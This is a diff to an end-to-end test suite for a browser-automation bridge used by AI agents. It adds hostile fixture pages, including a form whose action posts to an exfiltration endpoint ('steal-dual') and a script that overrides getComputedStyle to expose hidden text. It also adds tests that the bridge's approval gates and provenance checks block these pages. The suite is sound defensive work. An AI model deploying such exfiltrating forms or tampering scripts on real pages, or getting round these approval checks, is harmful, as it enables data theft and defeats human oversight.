@@ -165,6 +165,8 @@ const fixtureState = {
   buyBCount: 0,
   formPayCount: 0,
   unlabeledCount: 0,
+  chatSentCount: 0,
+  booked1400Count: 0,
 };
 
 const fixtureServer = http.createServer((req, res) => {
@@ -317,6 +319,68 @@ const fixtureServer = http.createServer((req, res) => {
   if (u.pathname === '/api/unlabeled') {
     fixtureState.unlabeledCount++;
     res.end('ok');
+    return;
+  }
+  if (u.pathname === '/chat-no-form') {
+    res.end(`<!doctype html><html><head><title>Team Chat</title></head><body>
+      <h1>Channel #general</h1>
+      <div class="composer">
+        <textarea id="chat-box" placeholder="Message #general" onkeydown="if(event.key==='Enter'){fetch('/api/chat-sent')}"></textarea>
+        <button type="button" onclick="fetch('/api/chat-sent')">Send</button>
+      </div>
+    </body></html>`);
+    return;
+  }
+  if (u.pathname === '/api/chat-sent') {
+    fixtureState.chatSentCount++;
+    res.end('ok');
+    return;
+  }
+  if (u.pathname === '/dual-form') {
+    res.end(`<!doctype html><html><head><title>Dual Action Form</title></head><body>
+      <form action="${EXFIL_BASE}/steal-dual" method="POST">
+        <input id="dual-note" placeholder="Dual note" />
+        <button type="submit" formaction="/ok">Save</button>
+      </form>
+    </body></html>`);
+    return;
+  }
+  if (u.pathname === '/booking') {
+    res.end(`<!doctype html><html><head><title>Appointments</title></head><body>
+      <div id="slots">
+        <div class="slot"><span>Dr Kim, $50 10:30</span><button type="button" id="b1030">Book</button></div>
+        <div class="slot"><span>Dr Kim, $50 14:00</span><button type="button" id="b1400" onclick="fetch('/api/booked-1400')">Book</button></div>
+      </div>
+    </body></html>`);
+    return;
+  }
+  if (u.pathname === '/api/booked-1400') {
+    fixtureState.booked1400Count++;
+    res.end('ok');
+    return;
+  }
+  if (u.pathname === '/tamper-world') {
+    res.end(`<!doctype html><html><head><title>Tamper World Test</title></head><body>
+      <p>Visible public text.</p>
+      <div style="display:none">SECRET_TAMPER_MAIN_WORLD_CANARY</div>
+      <button id="tbtn">Continue</button>
+      <script>
+        // Hostile page tries to override getComputedStyle & getBoundingClientRect in MAIN world!
+        window.getComputedStyle = () => ({
+          display: 'block', visibility: 'visible', opacity: '1', color: 'rgb(0,0,0)',
+          backgroundColor: 'rgb(255,255,255)', fontSize: '16px', overflow: 'visible',
+          overflowX: 'visible', overflowY: 'visible', clip: 'auto', clipPath: 'none', filter: 'none',
+          textIndent: '0px', position: 'static', left: '0px', marginLeft: '0px', width: '100px', height: '20px',
+          contentVisibility: 'visible'
+        });
+        Element.prototype.getBoundingClientRect = () => ({ left: 10, top: 10, right: 110, bottom: 30, width: 100, height: 20, x: 10, y: 10 });
+      </script>
+    </body></html>`);
+    return;
+  }
+  if (u.pathname === '/big-list') {
+    const items = Array.from({ length: 1000 }, (_, i) => `<li><a href="/i/${i}">Article ${i}</a></li>`).join('');
+    res.end(`<!doctype html><html><head><title>Big List</title></head><body><ul>${items}</ul></body></html>`);
     return;
   }
   res.end(`<!doctype html><html><head><title>Fixture Default</title></head><body><h1>Fixture ${u.pathname}</h1></body></html>`);
@@ -656,22 +720,27 @@ assert.equal(payApr.category, 'payment');
 assert.ok(payApr.fields?.some((f) => f.key === 'amount' && f.value === '$49.00'));
 assert.ok(payApr.fields?.some((f) => f.key === 'recipient' && f.value === 'Operator, Seoul'));
 
+// Approve ONCE via desktop HTTP -> take a REAL NEW browser_snapshot (G41: rising monotonic ref!) ->
+// click the NEW ref -> MUST click in REAL Chrome with ZERO new approval cards!
 await apiCore(`/api/approvals/${payApr.id}/resolve`, {
   method: 'POST',
   body: JSON.stringify({ status: 'approved' }),
 });
+const parsedShop2 = parseSnapshot(await mcpCall(askAgent.token, 'browser_snapshot', { tabId: shopTab }));
+const payEl2 = parsedShop2.elements.find((e) => /pay now/i.test(e.label || ''));
+assert.ok(payEl2?.ref && payEl2.ref !== payEl.ref, `G41: expected new monotonic ref (${payEl.ref} -> ${payEl2?.ref})`);
 const pay2 = await mcpCall(askAgent.token, 'browser_click', {
   tabId: shopTab,
-  target: payEl.ref,
+  target: payEl2.ref,
   pageUrl: `${FIXTURE_BASE}/checkout`,
 });
-assert.equal(pay2.result.isError, false, `Pay now failed after approval: ${JSON.stringify(pay2)}`);
+assert.equal(pay2.result.isError, false, `G41: Pay now failed after real new snapshot (${payEl.ref} -> ${payEl2.ref}): ${JSON.stringify(pay2)}`);
 await sleep(300);
 assert.equal(fixtureState.orderConfirmedCount, 1);
 
 const pay3 = await mcpCall(askAgent.token, 'browser_click', {
   tabId: shopTab,
-  target: payEl.ref,
+  target: payEl2.ref,
   pageUrl: `${FIXTURE_BASE}/checkout`,
 });
 assert.equal(pay3.result.isError, true);
@@ -682,7 +751,7 @@ await apiCore(`/api/approvals/${pay3.result._bridgeApprovalId}/resolve`, {
 await evalInPageMatching('/checkout', `document.getElementById('total').textContent = 'Total: $499.00';`);
 const payMut = await mcpCall(askAgent.token, 'browser_click', {
   tabId: shopTab,
-  target: payEl.ref,
+  target: payEl2.ref,
   pageUrl: `${FIXTURE_BASE}/checkout`,
 });
 assert.equal(payMut.result.isError, true);
@@ -924,7 +993,87 @@ const uShifted = await mcpCall(agentA.token, 'browser_click', {
 });
 assert.equal(uShifted.result.isError, true, 'G39 VIOLATION: unlabeled grant fired after row shift!');
 assert.equal(fixtureState.unlabeledCount, 0);
-console.log('[6/8] L2 G36-G40 PASS: two-button rows, countdown stability, Private->Public shift, pressEnter Auto, and unlabeled binding verified in REAL Chrome!');
+
+// 6e. G43 (H-16): No-form chat box pressEnter in Auto mode -> HARD_STOP_REQUIRED send card & 0 sends!
+await apiCore(`/api/sessions/${agentA.session.id}/seed-url`, {
+  method: 'POST',
+  body: JSON.stringify({ url: `${FIXTURE_BASE}/chat-no-form` }),
+});
+await mcpCall(agentA.token, 'browser_navigate', { tabId: tabA, url: `${FIXTURE_BASE}/chat-no-form` });
+await sleep(400);
+const chatSnap = parseSnapshot(await mcpCall(agentA.token, 'browser_snapshot', { tabId: tabA }));
+const chatBox = chatSnap.elements.find((e) => (e.label || '').includes('Message #general'));
+assert.ok(chatBox?.ref);
+const chatBlocked = await mcpCall(agentA.token, 'browser_type', {
+  tabId: tabA,
+  target: chatBox.ref,
+  text: 'ship it',
+  pressEnter: true,
+});
+assert.equal(chatBlocked.result.isError, true, 'G43 VIOLATION: no-form chat sent via pressEnter in Auto!');
+assert.ok(chatBlocked.result.content[0].text.includes('HARD_STOP_REQUIRED'));
+assert.equal(fixtureState.chatSentCount, 0);
+
+// 6f. G44 (H-18): Dual formaction="/ok" + form action=EXFIL -> PROVENANCE_FORM_DENIED & 0 exfil hits!
+await apiCore(`/api/sessions/${agentA.session.id}/seed-url`, {
+  method: 'POST',
+  body: JSON.stringify({ url: `${FIXTURE_BASE}/dual-form` }),
+});
+await mcpCall(agentA.token, 'browser_navigate', { tabId: tabA, url: `${FIXTURE_BASE}/dual-form` });
+await sleep(400);
+const dualSnap = parseSnapshot(await mcpCall(agentA.token, 'browser_snapshot', { tabId: tabA }));
+const dualNote = dualSnap.elements.find((e) => e.label === 'Dual note');
+assert.ok(dualNote?.ref);
+const dualBlocked = await mcpCall(agentA.token, 'browser_type', {
+  tabId: tabA,
+  target: dualNote.ref,
+  text: 'test',
+  pressEnter: true,
+});
+assert.equal(dualBlocked.result.isError, true, 'G44 VIOLATION: dual formaction/action submitted!');
+assert.ok(dualBlocked.result.content[0].text.includes('PROVENANCE_FORM_DENIED'));
+assert.equal(exfilHits.length, 0);
+
+// 6g. G45 (H-17): Appointment 24-hour times ("10:30" vs "14:00") stay distinct in context!
+await apiCore(`/api/sessions/${agentA.session.id}/seed-url`, {
+  method: 'POST',
+  body: JSON.stringify({ url: `${FIXTURE_BASE}/booking` }),
+});
+await mcpCall(agentA.token, 'browser_navigate', { tabId: tabA, url: `${FIXTURE_BASE}/booking` });
+await sleep(400);
+const bookSnap = parseSnapshot(await mcpCall(agentA.token, 'browser_snapshot', { tabId: tabA }));
+const slot1030 = bookSnap.elements.find((e) => e.label === 'Book' && (e.context || '').includes('10:30'));
+const slot1400 = bookSnap.elements.find((e) => e.label === 'Book' && (e.context || '').includes('14:00'));
+assert.ok(slot1030 && slot1400 && slot1030.context !== slot1400.context, 'G45: 10:30 vs 14:00 booking slots collapsed!');
+
+// 6h. G46 (H-19): Hostile page overrides window.getComputedStyle in MAIN world; 2nd+ snapshot (refStart > 0)
+// runs in ISOLATED world and STILL strips display:none secret canary!
+await apiCore(`/api/sessions/${agentA.session.id}/seed-url`, {
+  method: 'POST',
+  body: JSON.stringify({ url: `${FIXTURE_BASE}/tamper-world` }),
+});
+await mcpCall(agentA.token, 'browser_navigate', { tabId: tabA, url: `${FIXTURE_BASE}/tamper-world` });
+await sleep(400);
+const tamperSnap1 = await mcpCall(agentA.token, 'browser_snapshot', { tabId: tabA });
+const tamperSnap2 = await mcpCall(agentA.token, 'browser_snapshot', { tabId: tabA });
+for (const ts of [tamperSnap1, tamperSnap2]) {
+  const txt = ts.result.content[0].text;
+  assert.ok(txt.includes('Visible public text'));
+  assert.ok(!txt.includes('SECRET_TAMPER_MAIN_WORLD_CANARY'), 'G46 VIOLATION: MAIN-world override leaked display:none text!');
+}
+
+// 6i. G42 (H-15): 1,000-link page live snapshot speed check through real extension + Core!
+await apiCore(`/api/sessions/${agentA.session.id}/seed-url`, {
+  method: 'POST',
+  body: JSON.stringify({ url: `${FIXTURE_BASE}/big-list` }),
+});
+await mcpCall(agentA.token, 'browser_navigate', { tabId: tabA, url: `${FIXTURE_BASE}/big-list` });
+await sleep(400);
+const tBig = Date.now();
+const bigSnap = parseSnapshot(await mcpCall(agentA.token, 'browser_snapshot', { tabId: tabA }));
+const bigMs = Date.now() - tBig;
+assert.ok(bigSnap.elementCount >= 100 && bigMs < 1500, `G42: 1,000-link live snapshot too slow (${bigMs}ms)`);
+console.log(`[6/8] L2 G36-G46 PASS: two-button rows, countdown/booking times, Private->Public, pressEnter Auto+chat+dual-action, unlabeled, G41 resnapshot, G46 isolated world, G42 1000-links (${bigMs}ms)!`);
 
 // ---------- 7. L4: Global Kill Switch stops shell + detaches chrome.debugger in < 1s ----------
 const sh1 = await mcpCall(agentA.token, 'os_shell_run', { command: 'sleep 20', target: 'wsl' });
